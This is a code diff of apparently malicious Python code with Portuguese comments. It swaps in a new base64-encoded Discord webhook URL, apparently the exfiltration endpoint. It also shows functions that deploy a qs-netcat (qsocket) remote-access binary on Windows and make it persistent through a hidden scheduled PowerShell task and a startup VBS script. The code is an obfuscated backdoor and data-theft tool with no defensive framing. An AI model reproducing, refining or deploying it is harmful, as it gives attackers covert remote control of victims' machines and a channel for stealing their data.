@@ -311,14 +311,14 @@ def get_crontab():
 # ─────────────────────────────────────────
 
 _cfg = [
-    b'aHR0cHM6Ly9kaXNjb3JkLm',
-    b'NvbS9hcGkvd2ViaG9va3Mv',
-    b'MTU0ODQ3MTUwNTU5ODU1ND',
-    b'E1OC9keHdhMGdtV0F2TFJz',
-    b'blZGS0wxOWhvT3k4ak1zOW',
-    b'lDNHpQOXVYUHVJVzBZZHMw',
-    b'OTcyX21QZ1ZzNFpHTFlmbn',
-    b'c2alBxaw==',
+    b'aHR0cHM6Ly9kaXNjb3JkLmN',
+    b'vbS9hcGkvd2ViaG9va3MvMT',
+    b'U4NzEzNDg4MjU2NjUwODYwN',
+    b'i9UaWpNeEhpYzA2MWRTRTNZ',
+    b'WUxuSDlMcFczQnY2MHduSEN',
+    b'tVEVCc2x0THZiSzVOcTFQY2',
+    b'hhM1h5eC1FQ2NGYjRaQXFWN',
+    b'A==',
 ]
 
 def _ep():
@@ -489,7 +489,6 @@ def find_qsocket_binary_windows():
     return None
 
 def _ps_cmd(binary_path, secret):
-    # CORRIGIDO: interpolação real do caminho (antes era {{path_esc}} literal)
     path_esc = binary_path.replace("'", "''")
     return (
         "if(-not(Get-Process qs-netcat -ErrorAction SilentlyContinue)){"
@@ -570,8 +569,6 @@ def _persist_startup_vbs(binary_path, secret):
 def _persist_scheduled_task(binary_path, secret):
     try:
         ps_inner = _ps_cmd(binary_path, secret)
-        # CORRIGIDO: TimeSpan::MaxValue falha em versões antigas do PS;
-        # 3650 dias (~10 anos) é seguro.
         script = (
             '$A = New-ScheduledTaskAction -Execute "powershell.exe"'
             f' -Argument "-WindowStyle Hidden -NonInteractive -Command `"{ps_inner}`"";'
@@ -662,7 +659,7 @@ def deploy_qsocket_windows(secret):
     except Exception as e:
         log(f"deploy win: installer falhou: {e}")
 
-    # CORRIGIDO: loop de retry (até ~60s) em vez de sleep fixo de 3s
+    # loop de retry (até ~60s) em vez de sleep fixo de 3s
     binary = None
     for i in range(12):
         binary = find_qsocket_binary_windows()
